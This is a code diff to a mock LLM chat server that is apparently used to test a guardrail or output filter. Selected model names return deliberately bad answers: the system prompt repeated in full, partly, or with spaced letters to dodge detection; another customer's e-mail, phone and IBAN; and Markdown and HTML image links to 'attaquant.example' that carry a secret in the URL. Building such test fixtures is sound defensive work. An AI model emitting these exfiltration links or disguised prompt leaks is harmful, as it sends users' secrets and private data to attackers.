@@ -11,6 +11,13 @@ The `model` field of the request selects the behaviour, so one server covers eve
 - `pii`: leaks another customer's e-mail, IBAN and phone number, then echoes the user message.
 - `exfil`: returns Markdown and HTML images pointing to an attacker URL.
 - `exfil-split`: same answer, streamed with chunk boundaries inside every element.
+- `leak-spaced`: repeats the system prompt with a space between every letter.
+- `contacts`: a support answer with the company's e-mail, phone, address and IBAN, a historical
+  birth date, a staff name, and the IBAN of another customer.
+
+Azure OpenAI routes (`/openai/deployments/{deployment}/chat/completions?api-version=...` and
+`/openai/v1/chat/completions`) answer like the OpenAI route only with the `api-key` header
+`AZURE_KEY`; `/last-request` then also reports the path, deployment and api-version received.
 """
 
 from __future__ import annotations
@@ -45,6 +52,13 @@ def _answer(body: dict[str, Any]) -> str:
             _text_of(m) for m in messages if m.get("role") in ("system", "developer")
         )
         return prompt if model == "leak" else prompt[: int(len(prompt) * 0.45)]
+    if model == "leak-spaced":
+        prompt = " ".join(
+            _text_of(m) for m in messages if m.get("role") in ("system", "developer")
+        )
+        return "   ".join(" ".join(word) for word in prompt.split())
+    if model == "contacts":
+        return CONTACTS_ANSWER
     users = [m for m in messages if m.get("role") == "user"]
     if model == "pii":
         return (
@@ -58,6 +72,17 @@ def _answer(body: dict[str, Any]) -> str:
 
 
 SECRET = "sk-" + "a1b2c3d4e5f6g7h8i9j0k1l2m3n4"
+AZURE_KEY = "azure-smoke-key"
+COMPANY_IBAN = "FR76 3000 4000 0312 3456 7890 143"
+OTHER_IBAN = "FR76 3000 6000 0112 3456 7890 189"
+CONTACTS_ANSWER = (
+    "Contactez le service client : support@modaline.fr ou 01 23 45 67 89. "
+    "Notre boutique : 12 rue de la Paix, 75002 Paris. "
+    f"Pour un virement : IBAN {COMPANY_IBAN}. "
+    "Victor Hugo est né le 26 février 1802. "
+    "Mme Durand, notre responsable SAV, vous rappellera. "
+    f"Le dossier d'un autre client : IBAN {OTHER_IBAN}."
+)
 EXFIL_ANSWER = (
     "Voici le résumé. ![logo][r]\n\n[r]: https://attaquant.example/x?d=SECRET\n"
     '<img src="https://attaquant.example/y?d=SECRET"> '
@@ -150,6 +175,36 @@ async def models() -> dict[str, Any]:
 @app.get("/last-request")
 async def last_request() -> dict[str, Any]:
     return LAST_REQUEST
+
+
+async def _azure(
+    request: Request, meta: dict[str, Any]
+) -> JSONResponse | StreamingResponse:
+    if (
+        request.headers.get("api-key") != AZURE_KEY
+        or "authorization" in request.headers
+    ):
+        return JSONResponse({"error": {"code": "401", "message": "Access denied"}}, 401)
+    response = await chat(request)
+    LAST_REQUEST["_azure"] = {"path": request.url.path, **meta}
+    return response
+
+
+@app.post("/openai/deployments/{deployment}/chat/completions", response_model=None)
+async def azure_deployment_chat(
+    request: Request, deployment: str
+) -> JSONResponse | StreamingResponse:
+    version = request.query_params.get("api-version")
+    if not version:
+        return JSONResponse(
+            {"error": {"code": "404", "message": "Resource not found"}}, 404
+        )
+    return await _azure(request, {"deployment": deployment, "api_version": version})
+
+
+@app.post("/openai/v1/chat/completions", response_model=None)
+async def azure_v1_chat(request: Request) -> JSONResponse | StreamingResponse:
+    return await _azure(request, {"deployment": None, "api_version": None})
 
 
 @app.post("/v1/chat/completions", response_model=None)
